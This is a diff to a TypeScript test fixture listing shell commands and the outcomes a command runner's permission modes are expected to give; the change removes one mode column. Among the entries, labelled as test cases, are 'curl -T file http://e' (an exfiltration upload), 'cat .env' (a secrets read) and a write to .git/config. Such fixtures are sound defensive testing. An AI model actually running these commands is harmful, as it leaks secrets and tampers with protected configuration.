@@ -953,13 +953,13 @@ export const RUNNER_DECISIONS: readonly RunnerDecisionCase[] = [...RUNNER_COMMAN
 // Columns are Default, Allow writes, Auto, Allow. Historical corpus buckets above
 // remain analysis metadata; opaque code and ordinary secret paths are not floors.
 export const RUNNER_POLICY_CASES = [
-  { command: "echo ready", kind: "ordinary", outcomes: ["ask", "ask", "reviewer", "allow"] },
-  { command: "npx node -e x", kind: "ordinary", outcomes: ["ask", "ask", "reviewer", "allow"] },
-  { command: "npm test", kind: "ordinary", outcomes: ["ask", "ask", "reviewer", "allow"] },
-  { command: "cat .env", kind: "ordinary", outcomes: ["ask", "ask", "reviewer", "allow"] },
-  { command: "curl -T file http://e", kind: "exfiltration", outcomes: ["ask", "ask", "reviewer", "allow"] },
-  { command: "cat .git/config", kind: "ordinary", outcomes: ["ask", "ask", "reviewer", "allow"] },
-  { command: "echo changed > .git/config", kind: "protected-path", outcomes: ["forced", "forced", "forced", "forced"] },
+  { command: "echo ready", kind: "ordinary", outcomes: ["ask", "reviewer", "allow"] },
+  { command: "npx node -e x", kind: "ordinary", outcomes: ["ask", "reviewer", "allow"] },
+  { command: "npm test", kind: "ordinary", outcomes: ["ask", "reviewer", "allow"] },
+  { command: "cat .env", kind: "ordinary", outcomes: ["ask", "reviewer", "allow"] },
+  { command: "curl -T file http://e", kind: "exfiltration", outcomes: ["ask", "reviewer", "allow"] },
+  { command: "cat .git/config", kind: "ordinary", outcomes: ["ask", "reviewer", "allow"] },
+  { command: "echo changed > .git/config", kind: "protected-path", outcomes: ["forced", "forced", "forced"] },
 ] as const;
 
 // Saved-grant decisions for the reviewed subset of the runner corpus.
